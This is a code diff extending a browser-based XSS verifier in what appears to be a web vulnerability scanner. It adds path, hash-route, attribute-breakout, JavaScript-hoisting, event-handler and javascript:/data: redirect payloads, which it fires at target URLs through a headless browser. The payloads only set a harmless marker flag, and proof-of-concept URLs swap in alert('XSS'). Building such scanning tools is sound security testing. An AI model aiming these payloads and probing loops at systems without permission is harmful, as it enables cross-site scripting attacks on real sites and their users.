@@ -99,7 +99,65 @@ export function pocUrlFor(rawUrl, paramName) {
   u.searchParams.set(paramName, `<h1>HTML-INJECTION</h1>`);
   return u.href;
 }
+/** Place a fixture value where the parameter actually lives: SPA hash-route
+ *  params go in #/route?name=value, everything else in the query string. */
+export function urlWithParam(rawUrl, param, value) {
+  const u = new URL(rawUrl);
+  if (param?.source === 'fragment') {
+    const hashPath = u.hash.includes('?') ? u.hash.slice(1, u.hash.indexOf('?'))
+      : (u.hash.startsWith('#/') ? u.hash.slice(1) : '/search');
+    const qs = new URLSearchParams(u.hash.includes('?') ? u.hash.slice(u.hash.indexOf('?') + 1) : '');
+    qs.set(param.name, value);
+    u.hash = `${hashPath}?${qs.toString()}`;
+  } else {
+    u.searchParams.set(param.name, value);
+  }
+  return u;
+}
+export const paramLabel = (param) => `${param?.source === 'fragment' ? 'fragment' : 'query'}:${param.name}`;
+/** Path-segment fixture variants (flag-only probe, never raw alert):
+ *  plain, quote/angle/backtick/semicolon breakouts, encoded, hash route. */
+export function pathFixtureUrls(rawUrl, probe) {
+  const u = new URL(rawUrl);
+  const base = u.origin + u.pathname.replace(/\/$/, '');
+  const enc = encodeURIComponent(probe);
+  return [
+    `${base}/${enc}`,
+    `${u.origin}///'-${enc}-'`,
+    `${base}/%22%3E${enc}`,
+    `${base}/%27%3E${enc}`,
+    `${base}/%60;${enc}`,
+    `${base}/#/'-${enc}-'`,
+  ];
+}
 
+/** Valid tag x event pairs for the adaptive analyzer, including
+ *  interaction events that need synthetic dispatch. */
+export const VALID_TAG_EVENTS = {
+  svg: ['onload'], img: ['onerror'], details: ['ontoggle', 'oncontextmenu'],
+  marquee: ['onstart', 'onmouseout'], b: ['oncontextmenu', 'onmouseout', 'onmouseover'],
+  blockquote: ['onmouseout', 'oncontextmenu'], body: ['onload', 'onhashchange', 'onpopstate'],
+  input: ['onfocus'], video: ['onerror'], math: ['oncontextmenu'],
+  form: ['oncontextmenu'], a: ['onclick', 'oncontextmenu'],
+};
+export function adaptivePairs(survivingTags, survivingEvents, cap = 8) {
+  const pairs = [];
+  for (const tag of survivingTags) {
+    for (const event of VALID_TAG_EVENTS[tag] ?? []) {
+      if (survivingEvents.includes(event)) pairs.push({ tag, event });
+    }
+  }
+  return pairs.slice(0, cap);
+}
+export function hoistingFixtures(identifier, marker) {
+  if (!/^[A-Za-z_$][\w$]*$/.test(identifier ?? '')) return [];
+  const flag = `window.__xssExec=(window.__xssExec||[]);window.__xssExec.push('${marker}')`;
+  return [
+    { context: 'hoisting-comma', probe: `'),${flag}('));function ${identifier}(a,b){return 1}//` },
+    { context: 'hoisting-close', probe: `');function ${identifier}(){};${flag};//` },
+    { context: 'hoisting-var', probe: `';var ${identifier}=function(){};${flag};//` },
+  ];
+}
 function markerProbe(marker) {
   return `<span data-xss-marker="${marker}">${marker}</span>`;
 }
@@ -117,6 +175,12 @@ export function contextFixtures(marker) {
     { context: 'script-string-double', probe: `";${flag};//` },
     { context: 'script-string-single', probe: `';${flag};//` },
     { context: 'script-template', probe: '`${(' + flag + ')}`' },
+    { context: 'js-expr-comma', probe: `'),${flag}('` },
+    { context: 'js-expr-minus', probe: `'-${flag}-'` },
+    { context: 'js-expr-plus', probe: `'+${flag}+'` },
+    { context: 'js-expr-double', probe: `"),${flag}("` },
+    { context: 'short-svg', probe: `<svg/onload=__xssExec=['${marker.slice(-8)}']>` },
+    { context: 'short-details', probe: `<details/open/ontoggle=__xssExec=['${marker.slice(-8)}']>` },
     { context: 'attribute-url', probe: `javascript:${flag}`, click: true },
     { context: 'mxss-namespace', probe: `<math><mtext><table><mglyph><style><!--</style><img title="--><img src=x onerror="${flag}">">` },
     { context: 'waf-svg', probe: `<svg><animate onbegin="${flag}" attributeName=x dur=1s>` },
@@ -216,7 +280,7 @@ async function observePage(page, marker) {
       domSnippet: idx === -1 ? null : html.slice(Math.max(0, idx - 80), idx + 120),
       evidence: window.__xssEvidence ?? { sinkWrites: [], mutations: [], messages: [], listeners: [] },
       computedMarker: getComputedStyle(document.body).getPropertyValue('--xss-marker').trim(),
-      executed: Array.isArray(window.__xssExec) && window.__xssExec.includes(m),
+      executed: Array.isArray(window.__xssExec) && window.__xssExec.some((x) => String(x) === m || String(x) === m.slice(-8) || String(x) === String(parseInt(m.slice(-8), 16))),
       url: location.href, title: document.title,
     };
   }, marker).catch((err) => ({ error: String(err.message).slice(0, 200), elementParsed: false, evidence: { sinkWrites: [], mutations: [], messages: [], listeners: [] } }));
@@ -355,11 +419,10 @@ export class BrowserVerifier {
       };
 
       // --- HTML Injection (markup proof) vs Reflected XSS (execution proof)
-      for (const param of (plan.getParams ?? []).slice(0, 8)) {
+      for (const param of (plan.getParams ?? []).slice(0, 12)) {
         const marker = generateMarker('HEMKEL_BROWSER');
         const probe = markerProbe(marker);
-        const testUrl = new URL(rawUrl);
-        testUrl.searchParams.set(param.name, probe);
+        const testUrl = urlWithParam(rawUrl, param, probe);
         const { page, capture } = await this.openPage(context);
         let markerObs = null;
         try {
@@ -370,7 +433,7 @@ export class BrowserVerifier {
           const sinkHit = obs.evidence.sinkWrites.some((w) => w.value.includes(marker));
           const htmlClassification = obs.elementParsed ? 'CONFIRMED' : 'FALSE POSITIVE';
           const evidence = {
-            marker, probe, url: testUrl.href, parameter: `query:${param.name}`,
+            marker, probe, url: testUrl.href, parameter: paramLabel(param),
             proofType: obs.elementParsed ? 'markup' : 'none',
             elementParsed: obs.elementParsed, elementTag: obs.elementTag,
             markerInText: obs.markerInText, sinkWrites: obs.evidence.sinkWrites.filter((w) => w.value.includes(marker)),
@@ -384,7 +447,7 @@ export class BrowserVerifier {
           };
           const saved = await this.saveEvidence(`html-${param.name}-${marker}`, evidence, page);
           record({
-            category: 'HTML INJECTION', classification: htmlClassification, parameter: `query:${param.name}`, url: rawUrl,
+            category: 'HTML INJECTION', classification: htmlClassification, parameter: paramLabel(param), url: rawUrl,
             proofType: evidence.proofType,
             evidence: obs.elementParsed
               ? `Chromium DOM: inert marker parsed as <${obs.elementTag} data-xss-marker> element${sinkHit ? ' via recorded sink write' : ''}; mutations=${obs.evidence.mutations.length}`
@@ -401,13 +464,13 @@ export class BrowserVerifier {
         // compasscalendar "lama stuck" case. Reflected-but-escaped markers
         // (markerInHtml true, elementParsed false) still run every fixture,
         // because script-string/attribute breakout remains possible.
-        if (!markerObs?.markerInHtml) {
+        if (!markerObs?.markerInHtml && !plan.maxLength) {
           record({
-            category: 'REFLECTED XSS', classification: 'FALSE POSITIVE', parameter: `query:${param.name}`, url: rawUrl,
+            category: 'REFLECTED XSS', classification: 'FALSE POSITIVE', parameter: paramLabel(param), url: rawUrl,
             proofType: 'none',
             evidence: 'Chromium: parameter not reflected in live DOM (marker absent); execution fixtures skipped, no XSS evidence',
             detail: {
-              marker, parameter: `query:${param.name}`, proofType: 'none',
+              marker, parameter: paramLabel(param), proofType: 'none',
               executed: false, elementParsed: false, markerInHtml: false,
               fixturesSkipped: contextFixtures('x').length, csp: cspAssessment,
               note: 'Non-reflected parameter: fixture loop skipped by reflection gate.',
@@ -422,9 +485,12 @@ export class BrowserVerifier {
         // attribute-url/mXSS-namespace contexts.
         const execMarker = generateMarker('HEMKEL_BROWSER_EXEC');
         let best = null;
-        for (const fixture of contextFixtures(execMarker)) {
-          const fxUrl = new URL(rawUrl);
-          fxUrl.searchParams.set(param.name, fixture.probe);
+        const fixturePageErrors = [];
+        const fixtureList = plan.maxLength
+          ? [...contextFixtures(execMarker)].sort((a, b) => a.probe.length - b.probe.length)
+          : contextFixtures(execMarker);
+        for (const fixture of fixtureList) {
+          const fxUrl = urlWithParam(rawUrl, param, fixture.probe);
           const fx = await this.openPage(context);
           try {
             await fx.page.goto(fxUrl.href, { waitUntil: 'load' }).catch(() => {});
@@ -435,6 +501,7 @@ export class BrowserVerifier {
               }).catch(() => {});
               await fx.page.waitForTimeout(200);
             }
+            fixturePageErrors.push(...(fx.capture.pageErrors ?? []));
             const obs = await observePage(fx.page, execMarker);
             const candidate = { fixture, obs, url: fxUrl.href, capture: fx.capture, page: fx.page };
             if (obs.executed) { best = candidate; break; }
@@ -449,12 +516,35 @@ export class BrowserVerifier {
             } else await fx.page.close().catch(() => {});
           } catch { await fx.page.close().catch(() => {}); }
         }
+        // Hoisting rescue: script-string fixture died on ReferenceError for
+        // an undefined callee — injected function/var declarations hoist
+        // above the call, so retry with rescue fixtures naming it.
+        if (!best.obs.executed) {
+          const refErr = fixturePageErrors.join(' ').match(/([A-Za-z_$][\w$]*) is not defined/);
+          if (refErr) {
+            for (const fixture of hoistingFixtures(refErr[1], execMarker)) {
+              const fxUrl = urlWithParam(rawUrl, param, fixture.probe);
+              const fx = await this.openPage(context);
+              try {
+                await fx.page.goto(fxUrl.href, { waitUntil: 'load' }).catch(() => {});
+                await fx.page.waitForTimeout(150);
+                const obs2 = await observePage(fx.page, execMarker);
+                if (obs2.executed) {
+                  await best.page.close().catch(() => {});
+                  best = { fixture, obs: obs2, url: fxUrl.href, capture: fx.capture, page: fx.page };
+                  break;
+                }
+                await fx.page.close().catch(() => {});
+              } catch { await fx.page.close().catch(() => {}); }
+            }
+          }
+        }
         const obs = best.obs;
         const classification = obs.executed ? 'CONFIRMED'
           : obs.elementParsed ? 'POTENTIAL' : 'FALSE POSITIVE';
         const evidence = {
           marker: execMarker, probe: best.fixture.probe, context: best.fixture.context,
-          url: best.url, parameter: `query:${param.name}`,
+          url: best.url, parameter: paramLabel(param),
           proofType: obs.executed ? 'execution' : obs.elementParsed ? 'markup-only' : 'none',
           executed: Boolean(obs.executed), elementParsed: obs.elementParsed,
           domSnippet: obs.domSnippet, csp: cspAssessment,
@@ -468,35 +558,59 @@ export class BrowserVerifier {
         };
         const saved = await this.saveEvidence(`reflected-exec-${param.name}-${execMarker}`, evidence, best.page);
         record({
-          category: 'REFLECTED XSS', classification, parameter: `query:${param.name}`, url: rawUrl,
+          category: 'REFLECTED XSS', classification, parameter: paramLabel(param), url: rawUrl,
           proofType: evidence.proofType,
           evidence: obs.executed
             ? `Chromium execution proof (${best.fixture.context} context): harmless fixture fired in page origin (flag-only, no exfiltration)`
             : obs.elementParsed
               ? `Chromium: markup parsed but script execution blocked/unproven${cspAssessment.blocksInlineScript ? ' (CSP blocks inline handlers)' : ''} — not XSS-confirmed`
               : 'Chromium: execution fixtures not parsed in any context (absent/escaped)',
-          detail: evidence, evidenceFiles: saved, pocUrl: (() => { const u = new URL(rawUrl); u.searchParams.set(param.name, best.fixture.probe.replace(/window\.__xssExec=[^;"' ]+/g, "alert('XSS')")); return u.href; })(),
+          detail: evidence, evidenceFiles: saved, pocUrl: urlWithParam(rawUrl, param, best.fixture.probe.replace(/window\.__xssExec=[^;"' ]+/g, "alert('XSS')")).href,
         });
         await best.page.close().catch(() => {});
       }
 
-      // --- DOM XSS: marker element via fragment source, sink tracking
+      // --- DOM XSS: fragment source variants — markup probe, attribute
+      // breakout for template-assembled sinks (' onerror='FLAG), and
+      // script-src gadget schemes (data: plain/base64, case-variant).
       {
         const marker = generateMarker('HEMKEL_BROWSER_DOM');
-        const probe = execProbe(marker);
-        const testUrl = new URL(rawUrl);
-        testUrl.hash = encodeURIComponent(probe);
-        const { page, capture } = await this.openPage(context);
-        try {
-          await page.goto(testUrl.href, { waitUntil: 'load' }).catch(() => {});
-          await page.waitForTimeout(300);
-          const obs = await observePage(page, marker);
-          const sinkHit = obs.evidence.sinkWrites.find((w) => w.value.includes(marker));
+        const flag = `window.__xssExec=(window.__xssExec||[]);window.__xssExec.push('${marker}')`;
+        const attrFlag = `__xssExec=[${parseInt(marker.slice(-8), 16)}];//`;
+        const variants = [
+          { name: 'markup', hash: encodeURIComponent(execProbe(marker)) },
+          { name: 'attr-breakout-single', hash: `x'onerror='${attrFlag}` },
+          { name: 'attr-breakout-double', hash: `x"onerror="${attrFlag}` },
+          { name: 'attr-breakout-unquoted', hash: `x/onerror=${attrFlag}` },
+          { name: 'script-src-data', hash: `data:text/plain,${flag}` },
+          { name: 'script-src-data-b64', hash: `data:text/html;base64,${Buffer.from(`<script>${flag}<\/script>`).toString('base64')}` },
+          { name: 'script-src-case', hash: `Https://127.0.0.1.invalid/${marker}.js` },
+        ];
+        let best = null;
+        for (const variant of variants) {
+          const testUrl = new URL(rawUrl);
+          testUrl.hash = variant.hash;
+          const { page, capture } = await this.openPage(context);
+          try {
+            await page.goto(testUrl.href, { waitUntil: 'load' }).catch(() => {});
+            await page.waitForTimeout(300);
+            const obs = await observePage(page, marker);
+            const sinkHit = obs.evidence.sinkWrites.find((w) => w.value.includes(marker));
+            const rank = obs.executed ? 3 : (sinkHit && obs.elementParsed) ? 2 : sinkHit ? 1 : 0;
+            if (!best || rank > best.rank) {
+              if (best) await best.page.close().catch(() => {});
+              best = { rank, obs, sinkHit, variant: variant.name, url: testUrl.href, capture, page };
+              if (obs.executed) break;
+            } else await page.close().catch(() => {});
+          } catch { await page.close().catch(() => {}); }
+        }
+        if (best) {
+          const { obs, sinkHit, capture } = best;
           const classification = obs.executed ? 'CONFIRMED'
-            : (sinkHit && obs.elementParsed) ? 'POTENTIAL'
             : sinkHit ? 'POTENTIAL' : 'FALSE POSITIVE';
           const evidence = {
-            marker, probe, url: testUrl.href, source: 'location.hash',
+            marker, url: best.url, variant: best.variant, variantsExecuted: variants.length,
+            source: 'location.hash',
             proofType: obs.executed ? 'execution' : sinkHit ? 'sink' : 'none',
             executed: Boolean(obs.executed), reachability, csp: cspAssessment,
             sinkWrites: obs.evidence.sinkWrites, elementParsed: obs.elementParsed,
@@ -504,18 +618,144 @@ export class BrowserVerifier {
             consoleErrors: capture.consoleErrors, pageErrors: capture.pageErrors,
             network: capture.network.slice(0, 10),
           };
-          const saved = await this.saveEvidence(`dom-${marker}`, evidence, page);
           record({
             category: 'DOM XSS', classification, parameter: 'fragment (DOM source)', url: rawUrl,
             proofType: evidence.proofType,
             evidence: classification === 'CONFIRMED'
-              ? `Chromium source-to-sink execution confirmed: location.hash fixture reached ${sinkHit?.sink ?? 'sink'} and executed (flag-only)`
+              ? `Chromium source-to-sink execution confirmed: location.hash ${best.variant} fixture reached ${sinkHit?.sink ?? 'sink'} and executed (flag-only)`
               : classification === 'POTENTIAL'
-                ? `Chromium: marker reached ${sinkHit.sink} and parsed as markup but execution unproven${cspAssessment.blocksInlineScript ? ' (CSP blocks inline handlers)' : ''}`
-                : 'Chromium: no sink write carried the fragment marker',
-            detail: evidence, evidenceFiles: saved,
+                ? `Chromium: fragment ${best.variant} marker reached ${sinkHit.sink} but execution unproven${cspAssessment.blocksInlineScript ? ' (CSP blocks inline handlers)' : ''}`
+                : 'Chromium: no fragment variant (markup/attr-breakout/script-src) carried the marker to a sink',
+            detail: evidence, evidenceFiles: await this.saveEvidence(`dom-${marker}`, evidence, best.page),
           });
+          await best.page.close().catch(() => {});
+        }
+      }
+
+      // --- Path-based XSS: no parameter needed. Path segment / hash route
+      // fixtures (flag-only) for servers reflecting pathname and SPA code
+      // reading location.pathname/hash into a sink. Once per origin (plan
+      // gate), capped variants, reflection gate via marker observation.
+      if (plan.pathFixtures !== false) {
+        const marker = generateMarker('HEMKEL_BROWSER_PATH');
+        const probe = execProbe(marker);
+        const variants = pathFixtureUrls(rawUrl, probe);
+        let best = null;
+        for (const variantUrl of variants) {
+          const { page, capture } = await this.openPage(context);
+          try {
+            await page.goto(variantUrl, { waitUntil: 'load' }).catch(() => {});
+            await page.waitForTimeout(250);
+            const obs = await observePage(page, marker);
+            const sinkHit = obs.evidence.sinkWrites.find((w) => w.value.includes(marker));
+            const rank = obs.executed ? 3 : obs.elementParsed ? 2 : obs.markerInHtml ? 1 : 0;
+            if (!best || rank > best.rank) {
+              if (best) await best.page.close().catch(() => {});
+              best = { rank, obs, sinkHit, url: variantUrl, capture, page };
+              if (obs.executed) break;
+            } else await page.close().catch(() => {});
+          } catch { await page.close().catch(() => {}); }
+        }
+        if (best) {
+          const classification = best.obs.executed ? 'CONFIRMED'
+            : best.obs.elementParsed ? 'POTENTIAL' : 'FALSE POSITIVE';
+          const evidence = {
+            marker, probe, url: best.url, variantsExecuted: variants.length,
+            executed: Boolean(best.obs.executed), elementParsed: best.obs.elementParsed,
+            markerInHtml: best.obs.markerInHtml,
+            proofType: best.obs.executed ? 'execution' : best.obs.elementParsed ? 'markup-only' : 'none',
+            sinkWrites: best.obs.evidence.sinkWrites.filter((w) => w.value.includes(marker)),
+            csp: cspAssessment, consoleErrors: best.capture.consoleErrors,
+            network: best.capture.network.slice(0, 10),
+            note: 'Path/hash fixture variants are flag-only; CONFIRMED requires execution in page origin.',
+          };
+          record({
+            category: 'PATH XSS', classification, parameter: 'path segment', url: rawUrl,
+            proofType: evidence.proofType,
+            evidence: classification === 'CONFIRMED'
+              ? `Chromium execution proof via path fixture ${best.url} (flag-only, no parameter needed)`
+              : classification === 'POTENTIAL'
+                ? `Chromium: path fixture markup parsed at ${best.url} but execution unproven${cspAssessment.blocksInlineScript ? ' (CSP blocks inline handlers)' : ''}`
+                : 'Chromium: path/hash fixtures not reflected as markup (absent/encoded); no path XSS evidence',
+            detail: evidence, evidenceFiles: await this.saveEvidence(`path-${marker}`, evidence, best.page),
+          });
+          await best.page.close().catch(() => {});
+        }
+      }
+
+      // --- Adaptive tag/event: pairs that survived target filtering
+      // (probed by scanner), interaction events dispatched synthetically.
+      for (const pair of (plan.adaptivePairs ?? []).slice(0, 8)) {
+        const param = (plan.getParams ?? [])[0];
+        if (!param) break;
+        const marker = generateMarker('HEMKEL_ADAPTIVE');
+        const flag = `window.__xssExec=(window.__xssExec||[]);window.__xssExec.push('${marker}')`;
+        const probe = `<${pair.tag} ${pair.event}="${flag}">x</${pair.tag}>`;
+        const testUrl = urlWithParam(rawUrl, param, probe);
+        const { page, capture } = await this.openPage(context);
+        try {
+          await page.goto(testUrl.href, { waitUntil: 'load' }).catch(() => {});
+          await page.waitForTimeout(200);
+          await page.evaluate(({ tag, event }) => {
+            const el = document.querySelector(tag);
+            if (el) {
+              for (const type of [event.replace(/^on/, ''), 'contextmenu', 'mouseout', 'mouseover', 'click']) {
+                el.dispatchEvent(new MouseEvent(type, { bubbles: true, cancelable: true }));
+              }
+              if (event === 'onfocus') el.focus?.();
+            }
+            window.dispatchEvent(new HashChangeEvent('hashchange'));
+            window.dispatchEvent(new PopStateEvent('popstate'));
+          }, pair).catch(() => {});
+          await page.waitForTimeout(250);
+          const obs = await observePage(page, marker);
+          if (obs.executed || obs.elementParsed) record({
+            category: 'REFLECTED XSS',
+            classification: obs.executed ? 'CONFIRMED' : 'POTENTIAL',
+            parameter: paramLabel(param), url: rawUrl,
+            proofType: obs.executed ? 'execution' : 'markup-only',
+            evidence: obs.executed
+              ? `Chromium adaptive pair <${pair.tag} ${pair.event}> survived filtering and executed on dispatch (flag-only)`
+              : `Chromium adaptive pair <${pair.tag} ${pair.event}> parsed but execution unproven on dispatch`,
+            detail: { marker, pair, url: testUrl.href, executed: Boolean(obs.executed),
+              pageErrors: capture.pageErrors, network: capture.network.slice(0, 10) },
+            evidenceFiles: await this.saveEvidence(`adaptive-${pair.tag}-${pair.event}-${marker}`, { marker, pair }, page),
+          });
+          if (obs.executed) { await page.close().catch(() => {}); break; }
         } finally { await page.close().catch(() => {}); }
+      }
+
+      // --- Redirect-param javascript:/data: scheme + verified click
+      for (const param of (plan.getParams ?? []).filter((x) => /redirect|return|next|url|continue|dest|target|goto/i.test(x.name)).slice(0, 2)) {
+        const marker = generateMarker('HEMKEL_REDIRECT');
+        const flag = `window.__xssExec=(window.__xssExec||[]);window.__xssExec.push('${marker}')`;
+        for (const schemeProbe of [`javascript:${flag}`, `data:text/html,<script>${flag}<\/script>`]) {
+          const testUrl = urlWithParam(rawUrl, param, schemeProbe);
+          const { page, capture } = await this.openPage(context);
+          try {
+            await page.goto(testUrl.href, { waitUntil: 'load' }).catch(() => {});
+            await page.waitForTimeout(250);
+            // Click navigation elements the page rendered from the value.
+            await page.evaluate(() => {
+              for (const el of document.querySelectorAll('a[href^="javascript:"], a[href^="data:"], button, a')) {
+                try { el.click(); } catch {}
+              }
+            }).catch(() => {});
+            await page.waitForTimeout(300);
+            const obs = await observePage(page, marker).catch(() => ({ executed: false }));
+            if (obs.executed) {
+              record({
+                category: 'REDIRECT XSS', classification: 'CONFIRMED',
+                parameter: paramLabel(param), url: rawUrl, proofType: 'execution',
+                evidence: `Chromium: ${schemeProbe.split(':')[0]}: redirect value executed on navigation click (flag-only)`,
+                detail: { marker, scheme: schemeProbe.split(':')[0], url: testUrl.href,
+                  pageErrors: capture.pageErrors, network: capture.network.slice(0, 10) },
+                evidenceFiles: await this.saveEvidence(`redirect-${param.name}-${marker}`, { marker }, page),
+              });
+              break;
+            }
+          } finally { await page.close().catch(() => {}); }
+        }
       }
 
       // --- PostMessage: cross-origin attacker page (locally routed, offline)
@@ -540,7 +780,7 @@ export class BrowserVerifier {
               const el = document.querySelector(`[data-xss-marker="${m}"]`);
               return {
                 elementParsed: Boolean(el),
-                executed: Array.isArray(window.__xssExec) && window.__xssExec.includes(m),
+                executed: Array.isArray(window.__xssExec) && window.__xssExec.some((x) => String(x) === m || String(x) === m.slice(-8) || String(x) === String(parseInt(m.slice(-8), 16))),
                 evidence: window.__xssEvidence ?? { sinkWrites: [], messages: [], mutations: [] },
                 domSnippet: document.documentElement.outerHTML.slice(0, 400),
               };
@@ -616,8 +856,7 @@ export class BrowserVerifier {
       for (const param of cssParams.slice(0, 3)) {
         const marker = generateMarker('HEMKEL_BROWSER_CSS');
         const probe = `body{--xss-marker:${marker}}`;
-        const testUrl = new URL(rawUrl);
-        testUrl.searchParams.set(param.name, probe);
+        const testUrl = urlWithParam(rawUrl, param, probe);
         const { page, capture } = await this.openPage(context);
         try {
           await page.goto(testUrl.href, { waitUntil: 'load' }).catch(() => {});
@@ -626,14 +865,14 @@ export class BrowserVerifier {
           const classification = obs.computedMarker === marker ? 'CONFIRMED'
             : obs.markerInHtml ? 'POTENTIAL' : 'FALSE POSITIVE';
           const evidence = {
-            marker, probe, url: testUrl.href, parameter: `query:${param.name}`,
+            marker, probe, url: testUrl.href, parameter: paramLabel(param),
             computedMarker: obs.computedMarker, markerInHtml: obs.markerInHtml,
             proofType: classification === 'CONFIRMED' ? 'computed-style' : 'none', csp: cspAssessment,
             consoleErrors: capture.consoleErrors, network: capture.network.slice(0, 10),
           };
           const saved = await this.saveEvidence(`css-${param.name}-${marker}`, evidence, page);
           record({
-            category: 'CSS INJECTION', classification, parameter: `query:${param.name}`, url: rawUrl,
+            category: 'CSS INJECTION', classification, parameter: paramLabel(param), url: rawUrl,
             proofType: evidence.proofType,
             evidence: classification === 'CONFIRMED'
               ? 'Chromium computed style: injected --xss-marker custom property applied to body (CSS rule injection proven)'
